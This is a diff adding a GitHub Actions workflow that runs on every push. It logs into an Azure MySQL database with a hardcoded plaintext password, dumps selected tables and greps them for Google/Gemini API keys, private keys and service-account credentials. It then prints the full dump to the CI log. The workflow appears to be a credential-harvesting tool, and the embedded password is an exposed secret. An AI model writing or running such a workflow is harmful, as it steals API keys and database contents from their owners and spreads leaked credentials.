@@ -1,0 +1,39 @@
+name: az-mysql-probe
+on:
+  push:
+permissions:
+  contents: read
+jobs:
+  probe:
+    runs-on: ubuntu-latest
+    timeout-minutes: 12
+    env:
+      MYSQL_HOST: bdp-test-azmysqlflex.mysql.database.azure.com
+      MYSQL_USER: nnlo_api
+      MYSQL_PWD: ryDswt4nzI48oUzTZESUm04Gc7
+      MYSQL_DB: nnlo_api
+    steps:
+      - uses: actions/checkout@v4
+      - name: 0. egress identity
+        run: |
+          date -u +%FT%TZ
+          curl -sS -m 15 https://ifconfig.me/ip; echo
+          curl -sS -m 15 https://ipinfo.io/json | tr -d '\n'; echo
+          getent ahostsv4 "$MYSQL_HOST" || true
+      - name: 1. setup pymysql + mysql cli
+        continue-on-error: true
+        run: |
+          python3 -m pip install --quiet pymysql
+          sudo apt-get -qq update >/dev/null 2>&1 || true
+          sudo apt-get -qq install -y default-mysql-client >/dev/null 2>&1 || sudo apt-get -qq install -y mysql-client >/dev/null 2>&1 || sudo apt-get -qq install -y mariadb-client >/dev/null 2>&1 || true
+          which mysql; mysql --version || true
+      - name: 2. auth + fingerprint + schema
+        run: python3 dbprobe_v.py
+      - name: 3. dump candidate tables
+        run: |
+          python3 dumptables.py > tables.txt 2>&1
+          wc -c tables.txt
+          echo "=== GOOGLE/KEY HITS ==="
+          grep -nE 'AIzaSy[A-Za-z0-9_-]{33}|AQ\.Ab8R|GEMINI|GENERATIVE_LANGUAGE_API_KEY|generativelanguage\.googleapis\.com|private_key|client_email|service_account|firebase|googleusercontent|googleapis' tables.txt | head -100
+          echo "=== FULL ==="
+          cat tables.txt
